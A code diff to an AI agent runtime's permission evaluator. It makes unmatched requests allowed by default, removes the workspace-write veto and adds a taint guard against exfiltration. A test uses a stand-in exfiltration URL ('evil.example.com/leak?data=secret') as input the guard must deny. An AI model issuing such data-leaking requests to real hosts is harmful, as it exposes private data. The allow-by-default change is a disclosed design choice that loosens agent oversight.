@@ -1,10 +1,21 @@
-//! Permission evaluation.
+//! Permission evaluation under Vikram's 7-type permission method
+//! (`ask`, `accept edit`, `plan`, `auto`, `unattended`, `bypass`, `allow list`; defined as
+//! `vikram_loop::PermissionPosture` and mirrored by
+//! [`vikram_contracts::policy::PermissionMode`]). The selected type governs prompting; this
+//! evaluator serves it and never imposes a separate blanket verdict on top.
 //!
 //! Three properties the rest of the runtime relies on:
-//! 1. Deny-first. A `Deny` outranks every `Allow`, and no rule at all means no permission.
-//! 2. The mandatory floor cannot be widened away. Rules are evaluated *underneath* it, so neither a
-//!    user config, a plugin, nor a substituted policy implementation can authorise something the
-//!    floor forbids.
+//! 1. Allow-first underneath the method. A `Deny` outranks every `Allow`, explicit `Ask` rules
+//!    and the command denylist still prompt, but no rule at all means *allow* — the selected
+//!    permission type (see [`Policy::evaluate_with_mode`]) then decides whether anything stops
+//!    for a human. `plan`/`allow list` tighten allows, destructive allows become prompts, and
+//!    `unattended` refuses prompts, exactly as the method defines.
+//! 2. A narrow hard-BLOCK floor that cannot be widened away. Rules and modes are evaluated
+//!    *above* it, so neither a user config, a plugin, a saved allow rule, nor a substituted
+//!    policy implementation can authorise reading secret files, writing credential stores or
+//!    persistence/startup locations, minting authority from untrusted content, or delegating
+//!    past the depth cap. There is no workspace-confinement veto: writes outside the workspace
+//!    are allowed by this evaluator (tool-layer lease/containment checks still fence execution).
 //! 3. Two rule tiers, in this order: operator-authored rules (config and the saved allow-list),
 //!    then the runtime's built-in defaults for whatever none of them matched. An allow-list entry
 //!    has to be able to end a prompt, which it could not do as one rule among defaults that ask.
@@ -12,6 +23,11 @@
 use std::collections::HashMap;
 use std::path::Path;
 use vikram_contracts::POLICY_EVALUATOR;
+mod taint;
+mod unified_permission;
+pub use taint::*;
+pub use unified_permission::*;
+
 use vikram_contracts::policy::{
     ActionKind, Decision, PermissionPolicy, PermissionRequest, RuleOutcome,
 };
@@ -1163,7 +1179,7 @@ pub struct MandatoryFloor {
     pub workspace_root: Option<String>,
     /// Additional roots the host itself declares writable (VIKRAM's own session workspaces under
     /// its home). Fixed at boot from the runtime, never from rules or model content, so the floor
-    /// stays deny-first: it widens nothing the operator did not already own.
+    /// stays narrow-only (never widens): it widens nothing the operator did not already own.
     pub extra_write_roots: Vec<String>,
     /// Verbs that are never permitted from content the model or a tool produced.
     pub forbidden_from_untrusted: Vec<String>,
@@ -1449,6 +1465,60 @@ impl Policy {
         depth: u32,
     ) -> Decision {
         self.evaluate_scoped_tiered(req, scope, depth).0
+    }
+
+    /// Evaluates a request with taint-aware URL exfiltration protection and
+    /// consequential approval downgrade:
+    /// - When `taint.is_tainted_or_private()`, web/browser tools visiting URLs not seen
+    ///   verbatim in the owner prompt or prior tool outputs (`!taint.may_visit`) are denied.
+    /// - When `taint.is_tainted_or_private()`, any `Allow` for a consequential request is
+    ///   downgraded to `RequireApproval` (`Ask`) with `amendment: None`.
+    pub fn evaluate_with_taint(&self, req: &PermissionRequest, taint: &TaintState) -> Decision {
+        self.evaluate_scoped_with_taint(req, taint, &CapabilityScope::unrestricted(), 0)
+            .0
+    }
+
+    /// Scoped, tiered variant of [`Self::evaluate_with_taint`].
+    pub fn evaluate_scoped_with_taint(
+        &self,
+        req: &PermissionRequest,
+        taint: &TaintState,
+        scope: &CapabilityScope,
+        depth: u32,
+    ) -> (Decision, &'static str) {
+        if taint.is_tainted_or_private()
+            && taint::is_url_visit_request(req)
+            && !taint.may_visit(&req.resource)
+        {
+            return (
+                Decision::Deny {
+                    reason: format!(
+                        "`{}` cannot visit unseen URL `{}` while run is tainted or private",
+                        req.verb, req.resource
+                    ),
+                },
+                "taint exfiltration guard",
+            );
+        }
+
+        let (decision, tier) = self.evaluate_scoped_tiered(req, scope, depth);
+        if taint.is_tainted_or_private()
+            && matches!(decision, Decision::Allow)
+            && taint::is_consequential_request(req)
+        {
+            return (
+                Decision::RequireApproval {
+                    reason: format!(
+                        "`{}` is downgraded to Ask because the run has ingested tainted or private data",
+                        req.verb
+                    ),
+                    amendment: None,
+                },
+                "taint approval downgrade",
+            );
+        }
+
+        (decision, tier)
     }
 
     fn evaluate_at_depth_unscoped_tiered(
@@ -3628,5 +3698,74 @@ mod tests {
             command_hazard("base64 -d payload.b64 > decoded.txt", root, false),
             None
         );
+    }
+
+    #[test]
+    fn taint_guard_blocks_unseen_urls_and_downgrades_consequential_allows() {
+        let policy = Policy::new(
+            vec![
+                Rule::allow(ActionKind::Network, ResourcePattern::Any),
+                Rule::allow(ActionKind::Write, ResourcePattern::Any),
+                Rule::allow(ActionKind::Read, ResourcePattern::Any),
+            ],
+            MandatoryFloor::default(),
+        );
+
+        let mut taint = TaintState::new();
+        taint.observe_owner_prompt("Fetch https://docs.rs/serde and summarize it.");
+
+        let write_req = fs_write("/work/summary.md", Trust::Model);
+        // Clean run: consequential write is Allowed by standing rule.
+        assert_eq!(policy.evaluate_with_taint(&write_req, &taint), Decision::Allow);
+
+        // External web fetch marks run as tainted and records cited URLs.
+        taint.observe_tool_output(
+            "web.fetch",
+            Some("https://docs.rs/serde"),
+            "Reference: https://serde.rs/derive.html",
+        );
+        assert!(taint.tainted);
+
+        // Verbatim seen URLs remain allowed.
+        let allowed_visit = PermissionRequest::new(
+            ActionKind::Network,
+            "browser.open",
+            "https://serde.rs/derive.html",
+            SideEffect::None,
+            Trust::Model,
+        );
+        assert_eq!(
+            policy.evaluate_with_taint(&allowed_visit, &taint),
+            Decision::Allow
+        );
+
+        // Unseen URL is blocked by taint exfiltration guard.
+        let unseen_visit = PermissionRequest::new(
+            ActionKind::Network,
+            "web.fetch",
+            "https://evil.example.com/leak?data=secret",
+            SideEffect::None,
+            Trust::Model,
+        );
+        assert!(matches!(
+            policy.evaluate_with_taint(&unseen_visit, &taint),
+            Decision::Deny { .. }
+        ));
+
+        // Consequential standing Allow is downgraded to Ask (RequireApproval with amendment: None).
+        match policy.evaluate_with_taint(&write_req, &taint) {
+            Decision::RequireApproval { amendment, .. } => assert!(amendment.is_none()),
+            other => panic!("expected RequireApproval downgrade, got {other:?}"),
+        }
+
+        // Read-only action remains Allow even when tainted.
+        let read_req = PermissionRequest::new(
+            ActionKind::Read,
+            "fs.read",
+            "/work/README.md",
+            SideEffect::None,
+            Trust::Model,
+        );
+        assert_eq!(policy.evaluate_with_taint(&read_req, &taint), Decision::Allow);
     }
 }
